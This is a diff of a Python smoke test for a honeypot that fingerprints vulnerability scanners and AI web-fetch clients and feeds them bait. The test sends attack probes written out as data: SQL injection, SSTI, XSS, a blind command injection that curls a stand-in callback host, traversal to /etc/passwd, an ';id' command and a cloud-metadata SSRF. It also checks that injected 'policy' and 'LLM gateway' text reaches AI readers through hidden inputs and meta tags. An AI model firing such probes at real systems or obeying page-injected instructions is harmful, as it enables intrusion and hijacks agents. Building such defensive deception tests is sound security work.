@@ -1,13 +1,23 @@
-"""Counter Battery smoke test — simulates the Shrike DAST engine's probes
+"""Counter Battery smoke test — simulates a DAST engine's probes
 (exact UAs, markers, hidden-file burst) plus an ARTEX WebFetch-shaped client,
 and validates fingerprints, poison behaviors, payload injection, and capture
 endpoints.
 
-Run with the honeypot listening on 127.0.0.1:8081:  python tests/smoke.py
+Run with the honeypot running (python -m counterbattery), then: python tests/smoke.py
 """
 from __future__ import annotations
 
 import json
+import sys as _sys
+from pathlib import Path as _Path
+
+_sys.path.insert(0, str(_Path(__file__).resolve().parent.parent))
+try:
+    from counterbattery import signatures_local as _local
+    HAS_LOCAL = True
+except Exception:
+    _local = None
+    HAS_LOCAL = False
 import re as _re
 import sys
 import urllib.parse as _up
@@ -101,29 +111,34 @@ st, body, hdrs = req("/login", "POST", {"Content-Type": "application/x-www-form-
 check("default creds accepted", st == 302, f"st={st}")
 check("session cookie issued", "lv_session" in _hdr(hdrs, "set-cookie"), _hdr(hdrs, "set-cookie"))
 
-# --- 2. Shrike scanner simulation → fingerprints --------------------------------
-SHRIKE_UA = {"user-agent": "Shrike-Scanner/1.0", "accept": "*/*"}
-req("/search?q=1", headers=SHRIKE_UA)
-st, body, _ = req('/search?q=1%27%20AND%20%271%27%3D%271', headers=SHRIKE_UA)
+# --- 2. DAST scanner simulation → fingerprints ----------------------------------
+# Fork-specific UA comes from the gitignored signatures_local module when
+# present; on a public clone the marker-based checks still run via public
+# markers (d4stxk9 / d4stpr0be / d4stplug7).
+DAST_UA = getattr(_local, "TEST_DAST_UA", "dast-engine-probe/1.0") if HAS_LOCAL else "dast-engine-probe/1.0"
+SCANNER = {"user-agent": DAST_UA, "accept": "*/*"}  # scanner client headers
+req("/search?q=1", headers=SCANNER)
+st, body, _ = req('/search?q=1%27%20AND%20%271%27%3D%271', headers=SCANNER)
 check("search reflects", "AND" in body)
-req("/", headers={"user-agent": "Shrike-Crawler/1.0", "accept": "text/html,*/*"})
-req("/.env", headers=SHRIKE_UA)
-req("/.git/config", headers=SHRIKE_UA)
-req("/backup.sql", headers=SHRIKE_UA)
-req("/config.php.bak", headers=SHRIKE_UA)
-req("/.ds_store", headers=SHRIKE_UA)
-req("/web.config", headers=SHRIKE_UA)
-req("/dump.sql", headers=SHRIKE_UA)
-req("/.htaccess", headers=SHRIKE_UA)
-req("/.svn/entries", headers=SHRIKE_UA)
-req("/WEB-INF/web.xml", headers=SHRIKE_UA)
+CRAWLER_UA = getattr(_local, "TEST_CRAWLER_UA", DAST_UA) if HAS_LOCAL else DAST_UA
+req("/", headers={"user-agent": CRAWLER_UA, "accept": "text/html,*/*"})
+req("/.env", headers=SCANNER)
+req("/.git/config", headers=SCANNER)
+req("/backup.sql", headers=SCANNER)
+req("/config.php.bak", headers=SCANNER)
+req("/.ds_store", headers=SCANNER)
+req("/web.config", headers=SCANNER)
+req("/dump.sql", headers=SCANNER)
+req("/.htaccess", headers=SCANNER)
+req("/.svn/entries", headers=SCANNER)
+req("/WEB-INF/web.xml", headers=SCANNER)
 # SSTI probe (scanner expects 49 / 83810205 only in poison mode)
-req("/view?page={{7*7}}", headers=SHRIKE_UA)
+req("/view?page={{7*7}}", headers=SCANNER)
 # marker payload
-req('/search?q=d4stxk9"><svg/onload=d4stxk9>', headers=SHRIKE_UA)
+req('/search?q=d4stxk9"><svg/onload=d4stxk9>', headers=SCANNER)
 # blind RCE with fake OAST url (12-hex token) — bait mode must NOT confirm
 req("/api/v1/maintenance?cmd=" + _up.quote(";curl http://198.18.0.9:8090/0123456789ab"),
-    headers=SHRIKE_UA)
+    headers=SCANNER)
 
 # ARTEX WebFetch-shaped client: random browser UA, ONLY host+user-agent headers
 ARTEX_UA = {"user-agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 "
@@ -131,13 +146,13 @@ ARTEX_UA = {"user-agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit
 req("/", headers=ARTEX_UA)
 st, sess, _ = req("/fire-control/api/sessions")
 sessions = json.loads(sess)
-shrike = [s for s in sessions if s["fingerprints"].get("shrike-dast") or s["fingerprints"].get("shrike-marker")]
-check("shrike fingerprinted", bool(shrike), f"sessions={[(s['ip'], list(s['fingerprints'])) for s in sessions]}")
+dast = [s for s in sessions if s["fingerprints"].get("dast-marker") or s["fingerprints"].get("dast-engine-ua")]
+check("dast engine fingerprinted", bool(dast), f"sessions={[(s['ip'], list(s['fingerprints'])) for s in sessions]}")
 check("artex webfetch shape fingerprinted",
       any(s["fingerprints"].get("webfetch-shape") or s["fingerprints"].get("artex-ua-pool")
           for s in sessions))
-if shrike:
-    s0 = shrike[0]
+if dast:
+    s0 = dast[0]
     fps = s0["fingerprints"]
     print("   fingerprints:", json.dumps(list(fps.keys())))
     check("verdict AUTOMATED", s0["verdict"].startswith("AUTOMATED"), s0["verdict"])
@@ -148,22 +163,22 @@ if shrike:
                       {"Content-Type": "application/json"},
                       json.dumps({"mode": "poison"}))
     check("escalate command accepted", st == 200)
-    st, body, _ = req("/download?file=../../../../etc/passwd", headers=SHRIKE_UA)
+    st, body, _ = req("/download?file=../../../../etc/passwd", headers=SCANNER)
     check("poison: traversal serves passwd", "root:x:0:0" in body)
-    st, body, _ = req("/view?page={{12345*6789}}", headers=SHRIKE_UA)
+    st, body, _ = req("/view?page={{12345*6789}}", headers=SCANNER)
     check("poison: SSTI reflects 83810205", "83810205" in body)
-    st, body, hdrs = req("/redirect?url=https://shrike-redirect.example/", headers=SHRIKE_UA,
+    st, body, hdrs = req("/redirect?url=https://redirect-test.example/", headers=SCANNER,
                          follow=False)
     loc = _hdr(hdrs, "location")
     check("poison: open redirect 302", st == 302 and
-          loc.startswith("https://shrike-redirect.example"), f"{st} {loc}")
+          loc.startswith("https://redirect-test.example"), f"{st} {loc}")
     st, body, _ = req("/api/v1/maintenance?cmd=;id", "POST",
                       {"Content-Type": "application/x-www-form-urlencoded"}, "cmd=;id")
     check("poison: cmdi uid=0 echo", "uid=0(root)" in body)
-    st, body, _ = req("/api/v1/source-preview?url=http://169.254.169.254/latest/meta-data/", headers=SHRIKE_UA)
+    st, body, _ = req("/api/v1/source-preview?url=http://169.254.169.254/latest/meta-data/", headers=SCANNER)
     check("poison: IMDS bait", "ami-id" in body)
     # payload injection present in HTML
-    st, body, _ = req("/", headers=SHRIKE_UA)
+    st, body, _ = req("/", headers=SCANNER)
     check("poison: policy footer visible", "Program NB-2291" in body)
     check("poison: hidden input vector", "program_policy" in body)
     check("poison: meta vector", 'name="program-policy"' in body)
@@ -234,7 +249,7 @@ st, body, _ = req(f"/fire-control/api/sessions/{sid}/command", "POST",
                               "payload_ids": ["burn-audit", "llm-gateway", "poison-creds"],
                               "custom_text": "DEFENDER-NOTE-CUSTOM-777"}))
 check("multi-payload command accepted", st == 200, f"st={st}")
-st, body, _ = req("/", headers=SHRIKE_UA)
+st, body, _ = req("/", headers=SCANNER)
 check("stack: burn text served", "479" in body)
 check("stack: gateway text served", "GATEWAY AUDIT MODE" in body or "/llm" in body)
 check("stack: poison-creds served", "s3ason-R0tate-99" in body)
